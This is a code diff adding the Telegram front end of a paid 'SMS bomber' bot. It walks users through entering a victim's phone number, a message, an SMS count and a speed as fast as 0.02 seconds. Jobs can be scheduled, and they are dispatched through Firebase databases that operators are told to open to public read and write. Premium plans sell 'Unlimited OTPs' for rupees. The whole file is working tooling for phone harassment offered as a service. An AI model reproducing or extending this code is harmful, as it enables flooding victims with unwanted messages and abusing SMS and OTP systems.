+        [InlineKeyboardButton(f"{E_MONEYBAG} Add Credit", callback_data="admin_add_credit"),
+         InlineKeyboardButton(f"{E_CROSS} Remove Credit", callback_data="admin_remove_credit")],
+        [InlineKeyboardButton(f"{E_CROWN} Add Premium", callback_data="admin_add_premium"),
+         InlineKeyboardButton(f"{E_CROSS} Remove Premium", callback_data="admin_remove_premium")],
+        [InlineKeyboardButton(f"{E_CROSS} Ban User", callback_data="admin_ban"),
+         InlineKeyboardButton(f"{E_CHECK} Unban User", callback_data="admin_unban")],
+        [InlineKeyboardButton(f"{E_BOLT} Broadcast All", callback_data="admin_bcast_all"),
+         InlineKeyboardButton(f"{E_BOLT} Broadcast Admins", callback_data="admin_bcast_admins")],
+        [InlineKeyboardButton(f"{E_KEY} Protect Number", callback_data="admin_protect"),
+         InlineKeyboardButton(f"{E_CHECK} Unprotect Number", callback_data="admin_unprotect")],
+        [InlineKeyboardButton(f"{E_WIFI} Online Devices", callback_data="devices"),
+         InlineKeyboardButton(f"{E_CHART} Stats", callback_data="stats")],
+        [InlineKeyboardButton(f"{E_GEAR} Manage Firebases", callback_data="manage_fb"),
+         InlineKeyboardButton(f"{E_KEY} Generate Key", callback_data="gen_key")],
+        [InlineKeyboardButton(f"{E_BOLT} Firebase Logs", callback_data="fb_logs")],
+        [InlineKeyboardButton(f"{E_LINK} Add Force Join", callback_data="admin_add_fj"),
+         InlineKeyboardButton(f"{E_TRASH} Remove Force Join", callback_data="admin_remove_fj")],
+        [InlineKeyboardButton(f"{E_BACK} Back", callback_data="back_main")],
+    ]
+    return InlineKeyboardMarkup(buttons)
+
+def admin_panel_back_kb():
+    return InlineKeyboardMarkup([
+        [InlineKeyboardButton(f"{E_BACK} Back", callback_data="admin_panel")]
+    ])
+
+def force_join_kb(channels: List[Dict]):
+    kb = []
+    for ch in channels:
+        if ch["channel_username"]:
+            kb.append([InlineKeyboardButton(
+                f"{E_LINK} Join {ch['channel_title'] or '@' + ch['channel_username']}",
+                url=f"https://t.me/{ch['channel_username']}"
+            )])
+    kb.append([InlineKeyboardButton(
+        f"{E_CHECK} I've Joined",
+        callback_data="fj_check"
+    )])
+    return InlineKeyboardMarkup(kb)
+
+# ---------- BOT COMMANDS ----------
+(TARGET, MESSAGE, SMS_COUNT, SPEED, SCHEDULE) = range(5)
+
+async def ping(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    await update.message.reply_text(f"{E_BOLT} Pong! Bot is fast & online.", parse_mode=ParseMode.HTML)
+
+async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    eu = update.effective_user
+    db_update_profile(user_id, eu.username or "", eu.first_name or "")
+    get_user_credits(user_id)
+
+    if user_id not in ADMIN_IDS:
+        if await force_join_blocked(update, context, user_id):
+            return
+
+    credits = get_user_credits(user_id)
+    is_admin = user_id in ADMIN_IDS
+    is_premium = db_is_premium(user_id)
+    role_line = f"{E_CROWN} <b>Owner</b>" if is_admin else f"{E_BOLT} <b>User</b>"
+    title_line = f"     {E_FIRE} <b>𝓟𝓡𝓔𝓜𝓘𝓤𝓜 𝓛𝔁𝘽𝙤𝙢𝙗𝙚𝙧</b> {E_FIRE}"
+
+    credits_display = "∞ (Unlimited)" if is_premium else credits
+    prem_line = ""
+    if is_premium:
+        until = db_get_premium_until(user_id)
+        until_str = until.strftime("%d %b %Y %H:%M") if until else "?"
+        prem_line = f"{E_CROWN} <b>Premium:</b> ACTIVE (until {until_str})\n"
+
+    full_text = (
+        f"{LINE}\n"
+        f"{title_line}\n"
+        f"{LINE}\n\n"
+        f"{E_USER} <b>User ID:</b> <code>{user_id}</code>\n"
+        f"{E_CROWN} <b>Owner:</b> {OWNER_USERNAME}\n"
+        f"{E_MONEY} <b>Credits:</b> {credits_display}\n"
+        f"{prem_line}"
+        f"{E_STAR} <b>Role:</b> {role_line}\n\n"
+        f"{WLINE}\n"
+        f"{E_ROCKET} <b>Server:</b> Ubuntu\n"
+        f"{E_BOLT} <b>Multi-User:</b> Unlimited\n"
+        f"{E_CHECK} <b>Status:</b> Online\n"
+        f"{WLINE}\n\n"
+        f"{E_BOLT} Use the buttons below to navigate {E_STAR}"
+    )
+
+    await update.message.reply_text(
+        full_text,
+        reply_markup=get_main_keyboard(user_id),
+        parse_mode=ParseMode.HTML,
+    )
+
+async def force_join_blocked(update: Update, context: ContextTypes.DEFAULT_TYPE, user_id: int) -> bool:
+    channels = db_get_force_join_channels()
+    if not channels:
+        return False
+    not_joined = []
+    for ch in channels:
+        try:
+            member = await context.bot.get_chat_member(ch["channel_id"], user_id)
+            if member.status in ("creator", "administrator", "member", "restricted"):
+                continue
+        except Exception as e:
+            logger.warning(f"force_join check failed for {ch['channel_id']}: {e}")
+        not_joined.append(ch)
+    if not not_joined:
+        return False
+    lines = "\n".join(
+        f"{i+1}. {E_LINK} <b>{escape_html(ch['channel_title'] or ch['channel_username'] or ch['channel_id'])}</b>"
+        for i, ch in enumerate(not_joined)
+    )
+    text = (
+        f"{E_WARN} <b>FORCE JOIN REQUIRED</b>\n{LINE}\n"
+        f"You must join our channel(s) to use this bot:\n{lines}\n\n"
+        f"Join the channel(s) then tap <b>I've Joined</b> {E_BOLT}"
+    )
+    try:
+        if update.callback_query:
+            await update.callback_query.edit_message_text(text, parse_mode=ParseMode.HTML, reply_markup=force_join_kb(not_joined))
+        else:
+            await update.message.reply_text(text, parse_mode=ParseMode.HTML, reply_markup=force_join_kb(not_joined))
+    except Exception as e:
+        logger.warning(f"force_join prompt failed: {e}")
+    return True
+
+async def fj_check_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    user_id = update.effective_user.id
+    eu = update.effective_user
+    db_update_profile(user_id, eu.username or "", eu.first_name or "")
+    get_user_credits(user_id)
+    blocked = await force_join_blocked(update, context, user_id)
+    if blocked:
+        return
+    try:
+        await query.message.delete()
+    except Exception:
+        pass
+    await query.message.reply_text(
+        f"{E_CHECK} Force join verified! {E_BOLT} Welcome to the bot.",
+        reply_markup=get_main_keyboard(user_id),
+        parse_mode=ParseMode.HTML,
+    )
+
+async def balance_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    credits = get_user_credits(user_id)
+    is_premium = db_is_premium(user_id)
+    credits_display = "∞ (Unlimited)" if is_premium else credits
+    prem_line = ""
+    if is_premium:
+        until = db_get_premium_until(user_id)
+        until_str = until.strftime("%d %b %Y %H:%M") if until else "?"
+        prem_line = f"{E_CROWN} Premium: <b>ACTIVE</b> (until {until_str})\n"
+    text = (
+        f"{E_MONEY} <b>PREMIUM VAULT</b>\n"
+        f"{LINE}\n"
+        f"{E_STAR} Balance: <b>{credits_display}</b> credits\n"
+        f"{prem_line}{LINE}\n"
+        f"{E_GIFT} 1 SMS = 1 credit. Redeem a key to top up!"
+    )
+    await update.message.reply_text(text, parse_mode=ParseMode.HTML)
+
+async def history_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    jobs = db_get_jobs(limit=10, user_id=user_id)
+    if not jobs:
+        await update.message.reply_text(f"{E_TIME} No jobs found yet.")
+        return
+    text = f"{E_TIME} <b>PREMIUM HISTORY</b>\n" + f"{LINE}\n\n"
+    for j in jobs:
+        status_emoji = STATUS_EMOJI.get(j["status"], E_DOUBT)
+        text += f"{status_emoji} <code>{j['id']}</code> → {j['target']} <b>({j['status']})</b>\n"
+    await update.message.reply_text(text, parse_mode=ParseMode.HTML)
+
+async def redeem_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    args = context.args
+    if not args:
+        await update.message.reply_text("Usage: /redeem <key>", parse_mode=ParseMode.HTML)
+        return
+    key = args[0].strip()
+    success = db_redeem_key(key, user_id)
+    if success:
+        credits = get_user_credits(user_id)
+        await update.message.reply_text(
+            f"{E_CHECK} Key redeemed! You now have <b>{credits}</b> credits.",
+            parse_mode=ParseMode.HTML
+        )
+    else:
+        await update.message.reply_text(f"{E_CROSS} Invalid key, already used, or expired.")
+
+async def addkey_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if user_id not in ADMIN_IDS:
+        await update.message.reply_text("⛔ Unauthorized.")
+        return
+    args = context.args
+    if len(args) < 2:
+        await update.message.reply_text("Usage: /addkey <credits> <max_uses>\nExample: /addkey 100 5")
+        return
+    try:
+        credits = int(args[0])
+        max_uses = int(args[1])
+        if credits <= 0 or max_uses <= 0:
+            raise ValueError
+    except:
+        await update.message.reply_text(f"{E_CROSS} Please provide positive integers for credits and max_uses.")
+        return
+    key_string = generate_key_string()
+    db_add_key(key_string, credits, max_uses, user_id)
+    await update.message.reply_text(
+        f"{E_KEY} <b>KEY GENERATED</b>\n"
+        f"{LINE}\n"
+        f"🎟️ Key: <code>{key_string}</code>\n"
+        f"{E_MONEY} Credits: {credits}\n"
+        f"♻️ Max uses: {max_uses}\n"
+        f"{LINE}",
+        parse_mode=ParseMode.HTML
+    )
+
+async def addcredits_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if user_id not in ADMIN_IDS:
+        await update.message.reply_text("⛔ Unauthorized.")
+        return
+    args = context.args
+    if len(args) < 2:
+        await update.message.reply_text("Usage: /addcredits <user_id> <amount>")
+        return
+    try:
+        target_user = int(args[0])
+        amount = int(args[1])
+        if amount <= 0:
+            raise ValueError
+    except:
+        await update.message.reply_text(f"{E_CROSS} Invalid user_id or amount.")
+        return
+    update_user_credits(target_user, amount)
+    await update.message.reply_text(f"{E_CHECK} Added {amount} credits to user {target_user}.")
+
+async def cancel_job_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    args = context.args
+    if not args:
+        await update.message.reply_text("Usage: /cancel <job_id>")
+        return
+    job_id = args[0]
+    if job_id in running_jobs:
+        running_jobs[job_id].cancel()
+        del running_jobs[job_id]
+        db_update_job(job_id, status="cancelled", finished_at=datetime.now().isoformat())
+        await update.message.reply_text(f"{E_CHECK} Job {job_id} cancelled.")
+    else:
+        await update.message.reply_text(f"Job {job_id} not running or doesn't exist.")
+
+async def add_firebase_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if user_id not in ADMIN_IDS:
+        await update.message.reply_text("⛔ Unauthorized.")
+        return
+    args = context.args
+    if len(args) < 1:
+        await update.message.reply_text(
+            "Usage: <code>/addfb <url></code>\n\n"
+            "Add a Firebase Realtime Database URL.\n"
+            "Example: <code>/addfb https://your-project.firebaseio.com</code>",
+            parse_mode=ParseMode.HTML
+        )
+        return
+    url = args[0].strip()
+    if not url.startswith("http"):
+        await update.message.reply_text(f"{E_CROSS} Invalid URL. Must start with http:// or https://")
+        return
+
+    test = await firebase_request(url + "?shallow=true", "GET")
+
+    if isinstance(test, dict) and test.get("_error"):
+        status = test.get("status", 0)
+        msg = test.get("message", "Unknown error")
+        if status == 401:
+            await update.message.reply_text(
+                f"{E_CROSS} Authentication Error (401).\n"
+                "Your Firebase database requires authentication.\n"
+                "Update your Realtime Database rules to allow public read/write:\n"
+                "<code>{ \"rules\": { \".read\": true, \".write\": true } }</code>",
+                parse_mode=ParseMode.HTML
+            )
+        elif status == 403:
+            await update.message.reply_text(
+                f"{E_CROSS} Permission Denied (403).\n"
+                "Update your Firebase Realtime Database rules to allow public read/write."
+            )
+        else:
+            await update.message.reply_text(
+                f"{E_CROSS} Connection failed (HTTP {status}).\n"
+                f"Error: {msg}\n\n"
+                "Make sure:\n"
+                "1. URL is correct (e.g. https://your-project.firebaseio.com)\n"
+                "2. Database rules allow public read/write\n"
+                "3. Your internet connection is working"
+            )
+        return
+
+    try:
+        existing_ids = [int(i) for i in db_get_firebases().keys()]
+        fid = str(max(existing_ids) + 1) if existing_ids else "1"
+    except ValueError:
+        fid = str(len(db_get_firebases()) + 1)
+    db_add_firebase(fid, url, "")
+    await update.message.reply_text(f"{E_CHECK} Firebase added with ID <code>{fid}</code>.\nURL: {url}", parse_mode=ParseMode.HTML)
+
+async def delete_firebase_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if user_id not in ADMIN_IDS:
+        await update.message.reply_text("⛔ Unauthorized.")
+        return
+    args = context.args
+    if len(args) < 1:
+        await update.message.reply_text("Usage: /deletefb <id>\nExample: /deletefb 1")
+        return
+    fid = args[0].strip()
+    firebases = db_get_firebases()
+    if fid not in firebases:
+        await update.message.reply_text(f"{E_CROSS} Firebase with ID {fid} not found.")
+        return
+    db_delete_firebase(fid)
+    await update.message.reply_text(f"{E_CHECK} Firebase {fid} deleted.")
+
+async def broadcast_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if user_id not in ADMIN_IDS:
+        await update.message.reply_text(f"{E_CROSS} Unauthorized.")
+        return
+
+    conn = _connect()
+    c = conn.cursor()
+    c.execute("SELECT user_id FROM users")
+    rows = c.fetchall()
+    conn.close()
+    user_ids = [row[0] for row in rows]
+    if not user_ids:
+        await update.message.reply_text("No users found to broadcast.")
+        return
+
+    photo = None
+    caption = None
+    if update.message.photo:
+        photo = update.message.photo[-1].file_id
+        caption = update.message.caption or ""
+    else:
+        if context.args:
+            text = " ".join(context.args)
+            caption = text
+        else:
+            await update.message.reply_text("Usage: /broadcast <message> or send a photo with caption.", parse_mode=ParseMode.HTML)
+            return
+
+    if not caption and not photo:
+        await update.message.reply_text("Please provide a message or a photo with caption.")
+        return
+
+    caption_escaped = escape_html(caption) if caption else ""
+
+    sent_count = 0
+    fail_count = 0
+    for uid in user_ids:
+        try:
+            if photo:
+                await BOT.send_photo(
+                    chat_id=uid,
+                    photo=photo,
+                    caption=caption_escaped,
+                    parse_mode=ParseMode.HTML
+                )
+            else:
+                await BOT.send_message(
+                    chat_id=uid,
+                    text=caption_escaped,
+                    parse_mode=ParseMode.HTML
+                )
+            sent_count += 1
+            await asyncio.sleep(0.05)
+        except Exception as e:
+            logger.error(f"Failed to send broadcast to {uid}: {e}")
+            fail_count += 1
+
+    await update.message.reply_text(
+        f"📢 Broadcast sent!\n"
+        f"{E_CHECK} Delivered to: {sent_count} users\n"
+        f"{E_CROSS} Failed: {fail_count}"
+    )
+
+async def quick_bomb(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if user_id not in ADMIN_IDS and db_is_banned(user_id):
+        await update.message.reply_text(f"{E_CROSS} You are banned from using this bot.")
+        return
+    if user_id not in ADMIN_IDS and await force_join_blocked(update, context, user_id):
+        return
+    args = context.args
+    if len(args) < 2:
+        await update.message.reply_text("Usage: /bomb <target> <message>\nThis will send 1 SMS per device (max 10).", parse_mode=ParseMode.HTML)
+        return
+    target = args[0]
+    message = " ".join(args[1:])
+    is_premium_user = db_is_premium(user_id)
+    count = 10 if is_premium_user else min(10, get_user_credits(user_id))
+    if not is_premium_user and count == 0:
+        await update.message.reply_text(f"{E_CROSS} You have no credits. Use /redeem or /balance.")
+        return
+    firebases = db_get_firebases()
+    if not firebases:
+        await update.message.reply_text(f"{E_CROSS} No Firebase configured.")
+        return
+    fb_ids = list(firebases.keys())
+    chat_id = update.effective_chat.id
+    job_id = str(uuid4())[:8]
+    db_add_job(job_id, target, message, fb_ids, chat_id, count, 0.1, user_id)
+    task = asyncio.create_task(execute_bomb_job(job_id, target, message, fb_ids, count, 0.1, user_id, None))
+    running_jobs[job_id] = task
+    await update.message.reply_text(
+        f"{E_BOOM} <b>QUICK BOMB LAUNCHED!</b>\n" + f"{LINE}\n" +
+        f"{E_TARGET} Job ID: <code>{job_id}</code>\n{E_CHART} Progress will show here.",
+        parse_mode=ParseMode.HTML
+    )
+
+# ---------- BOMB WIZARD ----------
+async def bomb_wizard_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = update.effective_user.id
+    if user_id not in ADMIN_IDS and db_is_banned(user_id):
+        target_msg = update.message if update.message else (update.callback_query.message if update.callback_query else None)
+        if target_msg:
+            await target_msg.reply_text(f"{E_CROSS} You are banned from using this bot.")
+        return ConversationHandler.END
+    if user_id not in ADMIN_IDS and await force_join_blocked(update, context, user_id):
+        return ConversationHandler.END
+    if update.callback_query:
+        query = update.callback_query
+        await query.answer()
+        await query.message.reply_text(
+            f"{E_BOOM} <b>LAUNCH BOMB</b>\n"
+            f"{LINE}\n"
+            f"{E_TARGET} Please enter the target phone number (with country code, e.g., 919876543210):\n"
+            "You can also type /cancel to abort.",
+            parse_mode=ParseMode.HTML
+        )
+    else:
+        await update.message.reply_text(
+            f"{E_BOOM} <b>LAUNCH BOMB</b>\n"
+            f"{LINE}\n"
+            f"{E_TARGET} Please enter the target phone number (with country code, e.g., 919876543210):\n"
+            "You can also type /cancel to abort.",
+            parse_mode=ParseMode.HTML
+        )
+    return TARGET
+
+async def bomb_target(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    text = update.message.text.strip()
+    if text in ["🚀 Launch Bomb", "💰 Balance", "📊 Status", "📅 History", "🔑 Redeem Key", "💎 Buy Credit", "👑 Admin Panel"]:
+        context.user_data.clear()
+        await button_handler(update, context)
+        return ConversationHandler.END
+    if not text.isdigit():
+        await update.message.reply_text(f"{E_CROSS} Please enter a valid numeric phone number.")
+        return TARGET
+    context.user_data["target"] = text
+    await update.message.reply_text(f"{E_MSG} Now enter the message you want to send:")
+    return MESSAGE
+
+async def bomb_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    text = update.message.text
+    if text in ["🚀 Launch Bomb", "💰 Balance", "📊 Status", "📅 History", "🔑 Redeem Key", "💎 Buy Credit", "👑 Admin Panel"]:
+        context.user_data.clear()
+        await button_handler(update, context)
+        return ConversationHandler.END
+    context.user_data["message"] = text
+    user_id = update.effective_user.id
+    credits = get_user_credits(user_id)
+    await update.message.reply_text(
+        f"{E_MSG} How many SMS do you want to send? (You have <b>{credits}</b> credits, each SMS costs 1 credit)\n"
+        "Enter a number:",
+        parse_mode=ParseMode.HTML
+    )
+    return SMS_COUNT
+
+async def bomb_sms_count(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    text = update.message.text
+    if text in ["🚀 Launch Bomb", "💰 Balance", "📊 Status", "📅 History", "🔑 Redeem Key", "💎 Buy Credit", "👑 Admin Panel"]:
+        context.user_data.clear()
+        await button_handler(update, context)
+        return ConversationHandler.END
+    try:
+        count = int(text)
+        if count <= 0:
+            raise ValueError
+    except:
+        await update.message.reply_text(f"{E_CROSS} Please enter a positive integer.")
+        return SMS_COUNT
+    user_id = update.effective_user.id
+    credits = get_user_credits(user_id)
+    if not db_is_premium(user_id) and count > credits:
+        await update.message.reply_text(
+            f"⚠️ You have only {credits} credits. Sending {count} SMS would require {count} credits.\n"
+            f"Please enter a number up to {credits} or /cancel."
+        )
+        return SMS_COUNT
+    context.user_data["sms_count"] = count
+    keyboard = [
+        [InlineKeyboardButton("🐢 Slow (1s)", callback_data="speed_slow")],
+        [InlineKeyboardButton("⚡ Medium (0.5s)", callback_data="speed_medium")],
+        [InlineKeyboardButton("🚀 Fast (0.1s)", callback_data="speed_fast")],
+        [InlineKeyboardButton("💥 Lightning (0.02s)", callback_data="speed_lightning")],
+    ]
+    await update.message.reply_text(
+        f"{E_BOLT} <b>SELECT SPEED</b>\n"
+        f"{LINE}\n"
+        "Choose the sending speed (delay between messages):",
+        reply_markup=InlineKeyboardMarkup(keyboard),
+        parse_mode=ParseMode.HTML
+    )
+    return SPEED
+
+async def bomb_speed(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    data = query.data
+    if data == "speed_slow":
+        delay = 1.0
+    elif data == "speed_medium":
+        delay = 0.5
+    elif data == "speed_fast":
+        delay = 0.1
+    elif data == "speed_lightning":
+        delay = 0.02
+    else:
+        delay = 0.5
+    context.user_data["delay"] = delay
+    keyboard = [
+        [InlineKeyboardButton(f"{E_ROCKET} Now", callback_data="bomb_now")],
+        [InlineKeyboardButton(f"{E_TIME} Schedule", callback_data="bomb_schedule_btn")],
+    ]
+    await query.message.reply_text(
+        f"{E_TIME} Delay set to <b>{delay}s</b>.\n\n"
+        f"{E_BOOM} <b>Launch now or schedule for later?</b>",
+        reply_markup=InlineKeyboardMarkup(keyboard),
+        parse_mode=ParseMode.HTML
+    )
+    return SCHEDULE
+
+async def _launch_bomb_job(update: Update, context: ContextTypes.DEFAULT_TYPE, schedule_time, reply_func):
+    user_id = update.effective_user.id
+    chat_id = update.effective_chat.id
+    target = context.user_data["target"]
+    message = context.user_data["message"]
+    count = context.user_data["sms_count"]
+    delay = context.user_data["delay"]
+
+    if not db_is_premium(user_id) and get_user_credits(user_id) < count:
+        await reply_func(f"{E_CROSS} Insufficient credits. Please redeem a key first.")
+        return False
+
+    firebases = db_get_firebases()
+    if not firebases:
+        await reply_func(f"{E_CROSS} No Firebase configured. Contact admin.")
+        return False
+
+    fb_ids = list(firebases.keys())
+    job_id = str(uuid4())[:8]
+    db_add_job(job_id, target, message, fb_ids, chat_id, count, delay, user_id)
+    task = asyncio.create_task(execute_bomb_job(job_id, target, message, fb_ids, count, delay, user_id, schedule_time))
+    running_jobs[job_id] = task
+
+    schedule_msg = f"{E_TIME} <b>Scheduled for:</b> <code>{schedule_time.strftime('%Y-%m-%d %H:%M')}</code>" if schedule_time else f"{E_ROCKET} <b>Running now...</b>"
+    await reply_func(
+        f"{E_BOOM} <b>BOMB LAUNCHED!</b> {E_PARTY}\n"
+        f"{LINE}\n"
+        f"{E_TARGET} Job ID: <code>{job_id}</code>\n"
+        f"{E_TARGET} Target: <code>{target}</code>\n"
+        f"{E_MSG} Count: {count} | {E_BOLT} Speed: {delay}s\n"
+        f"{schedule_msg}\n"
+        f"{LINE}\n"
+        f"{E_CHART} Progress bar will appear here shortly {E_STAR}",
+        parse_mode=ParseMode.HTML
+    )
+    return True
+
+async def bomb_now(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    launched = await _launch_bomb_job(update, context, None, query.message.reply_text)
+    if launched:
+        try:
+            await query.edit_message_text(f"{E_ROCKET} <b>Bomb launched!</b>")
+        except Exception:
+            pass
+    context.user_data.clear()
+    return ConversationHandler.END
+
+async def bomb_schedule_btn(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    await query.message.reply_text(
+        f"{E_TIME} Send date/time in format <code>YYYY-MM-DD HH:MM</code> (e.g., 2025-12-31 23:59) or 'now' to send immediately.",
+        parse_mode=ParseMode.HTML
+    )
+    return SCHEDULE
+
+async def bomb_schedule(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    text = update.message.text.strip().lower()
+    if text in ["🚀 Launch Bomb", "💰 Balance", "📊 Status", "📅 History", "🔑 Redeem Key", "💎 Buy Credit", "👑 Admin Panel"]:
+        context.user_data.clear()
+        await button_handler(update, context)
+        return ConversationHandler.END
+
+    try:
+        if text == "now":
+            schedule_time = None
+        else:
+            try:
+                schedule_time = datetime.strptime(text, "%Y-%m-%d %H:%M")
+                if schedule_time <= datetime.now():
+                    await update.message.reply_text(f"{E_WARN} Scheduled time must be in the future. Send again.")
+                    return SCHEDULE
+            except ValueError:
+                await update.message.reply_text(f"{E_CROSS} Invalid format. Use <code>YYYY-MM-DD HH:MM</code> or 'now'.", parse_mode=ParseMode.HTML)
+                return SCHEDULE
+
+        await _launch_bomb_job(update, context, schedule_time, update.message.reply_text)
+        context.user_data.clear()
+        return ConversationHandler.END
+    except Exception as e:
+        logger.error(f"Error in bomb_schedule: {e}")
+        await update.message.reply_text(f"{E_CROSS} An error occurred: {str(e)}")
+        return ConversationHandler.END
+
+async def cancel_conversation(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    await update.message.reply_text(f"{E_CROSS} Operation cancelled.")
+    return ConversationHandler.END
+
+# ---------- BUTTON HANDLER ----------
+async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    text = update.message.text
+    user_id = update.effective_user.id
+    eu = update.effective_user
+    db_update_profile(user_id, eu.username or "", eu.first_name or "")
+
+    if user_id not in ADMIN_IDS:
+        if await force_join_blocked(update, context, user_id):
+            return
+
+    # Remove emoji prefixes for button detection
+    clean_text = text
+    for emoji_char in [E_BOOM, E_MONEYBAG, E_CHART, E_TIME, E_KEY, E_DIAMOND, E_CROWN]:
+        if emoji_char and clean_text.startswith(emoji_char):
+            clean_text = clean_text[len(emoji_char):].strip()
+
+    if context.user_data.get("awaiting_redeem"):
+        key = text.strip()
+        success = db_redeem_key(key, user_id)
+        if success:
+            credits = get_user_credits(user_id)
+            await update.message.reply_text(
+                f"{E_KEY} <b>KEY REDEEMED!</b>\n" + f"{LINE}\n" +
+                f"{E_MONEY} You now have <b>{credits}</b> credits.\n" + f"{LINE}",
+                parse_mode=ParseMode.HTML
+            )
+        else:
+            await update.message.reply_text(f"{E_CROSS} Invalid key, already used, or expired.")
+        context.user_data.pop("awaiting_redeem", None)
+        return
+
+    if context.user_data.get("admin_action"):
+        if user_id not in ADMIN_IDS:
+            context.user_data.pop("admin_action", None)
+            await update.message.reply_text(f"{E_CROSS} Unauthorized.")
+            return
+        action = context.user_data.pop("admin_action")
+        await process_admin_action(update, context, action, text)
+        return
+
+    if "Launch Bomb" in clean_text or text == "🚀 Launch Bomb":
+        await bomb_wizard_start(update, context)
+    elif "Balance" in clean_text or text == "💰 Balance":
+        await balance_command(update, context)
+    elif "Status" in clean_text or text == "📊 Status":
+        jobs = db_get_jobs(limit=10, user_id=user_id)
+        if not jobs:
+            await update.message.reply_text(f"{E_CHART} You have no bombing jobs yet.")
+            return
+        text_out = f"{E_CHART} <b>PREMIUM STATUS REPORT</b>\n" + f"{LINE}\n\n"
+        for j in jobs:
+            status_emoji = STATUS_EMOJI.get(j["status"], E_DOUBT)
+            success = j.get("success_count") or 0
+            fail = j.get("fail_count") or 0
+            total = j.get("total_sms", 0)
+            credit_used = j.get("credit_used", 0)
+            text_out += (
+                f"{status_emoji} <b>Job:</b> <code>{j['id']}</code>\n"
+                f"   {E_TARGET} Target: <code>{j['target']}</code>\n"
+                f"   {E_MSG} Total: {total} | {E_CHECK} {success} | {E_CROSS} {fail}\n"
+                f"   {E_MONEY} Cost: {credit_used} | {E_TIME} {j['created_at'][:16]}\n"
+                f"   {E_PIN} <b>{j['status']}</b>\n"
+                f"   {'─' * 29}\n"
+            )
+        await update.message.reply_text(text_out, parse_mode=ParseMode.HTML)
+    elif "History" in clean_text or text == "📅 History":
+        await history_command(update, context)
+    elif "Redeem Key" in clean_text or text == "🔑 Redeem Key":
+        context.user_data["awaiting_redeem"] = True
+        await update.message.reply_text(
+            f"{E_KEY} <b>REDEEM KEY</b>\n"
+            f"{LINE}\n"
+            "Please send the key you want to redeem.\n"
+            f"Example: <code>ABCD1234</code> {E_GIFT}",
+            parse_mode=ParseMode.HTML
+        )
+    elif "Buy Credit" in clean_text or text == "💎 Buy Credit":
+        plans = [
+            ("𝓦𝓮𝓮𝓴𝓵𝔂 𝓤𝓷𝓵𝓲𝓶𝓲𝓽𝓮𝓭 ₹199 — 7 Days",
+             "I want Bomber Bot Premium of ₹199 — 7 Days — Unlimited OTPs"),
+            ("𝓜𝓸𝓷𝓽𝓱𝓵𝔂 𝓤𝓷𝓵𝓲𝓶𝓲𝓽𝓮𝓭 ₹549 — 30 Days",
+             "I want Bomber Bot Premium of ₹549 — 30 Days — Unlimited OTPs"),
+            ("𝓛𝓲𝓯𝓮𝓽𝓲𝓶𝓮 𝓤𝓷𝓵𝓲𝓶𝓲𝓽𝓮𝓭 ₹1199 — Forever",
+             "I want Bomber Bot Premium of ₹1199 — Forever — Unlimited OTPs"),
+        ]
+        plan_buttons = [
+            (plans[0][0], plans[0][1]),
+            (plans[1][0], plans[1][1]),
+            (plans[2][0], plans[2][1]),
+        ]
+        keyboard = [
+            [InlineKeyboardButton(label, url=f"https://t.me/ftgamer2?text={quote(msg)}")]
+            for label, msg in plan_buttons
+        ]
+        await update.message.reply_text(
+            f"{E_MONEY} <b>BUY CREDITS</b>\n"
+            f"{LINE}\n"
+            f"To buy credits, choose your premium plan below {E_BOLT}\n"
+            f"{LINE}",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup(keyboard)
+        )
+    elif "Admin Panel" in clean_text or text == "👑 Admin Panel":
+        if user_id not in ADMIN_IDS:
+            await update.message.reply_text(f"{E_CROSS} Unauthorized.")
+            return
+        await show_admin_panel_from_message(update)
+    else:
+        pass
+
+# ---------- ADMIN ACTIONS ----------
+async def show_admin_panel_from_message(update: Update):
+    await update.message.reply_text(
+        f"{E_CROWN} <b>ADMIN PANEL</b>\n"
+        f"{LINE}\n"
+        f"Total Users: <b>{db_count_users()}</b>\n"
+        f"Premium Users: <b>{db_count_premium_users()}</b>\n"
+        f"{LINE}",
+        parse_mode=ParseMode.HTML,
+        reply_markup=admin_panel_keyboard()
+    )
+
+async def process_admin_action(update: Update, context: ContextTypes.DEFAULT_TYPE, action: str, text: str):
+    text = text.strip()
+    reply_kb = get_main_keyboard(update.effective_user.id)
+    if action == "add_admin":
+        try:
+            new_id = int(text.split()[0])
+        except (ValueError, IndexError):
+            await update.message.reply_text(f"{E_CROSS} Invalid user ID. Format: <code>user_id</code>", parse_mode=ParseMode.HTML)
+            return
+        if new_id not in ADMIN_IDS:
+            ADMIN_IDS.append(new_id)
+            db_add_extra_admin(new_id)
+        await update.message.reply_text(
+            f"{E_CHECK} <b>ADMIN ADDED</b>\n{LINE}\n{E_CROWN} {new_id} is now an admin.",
+            parse_mode=ParseMode.HTML, reply_markup=reply_kb
+        )
+    elif action == "remove_admin":
+        try:
+            rm_id = int(text.split()[0])
+        except (ValueError, IndexError):
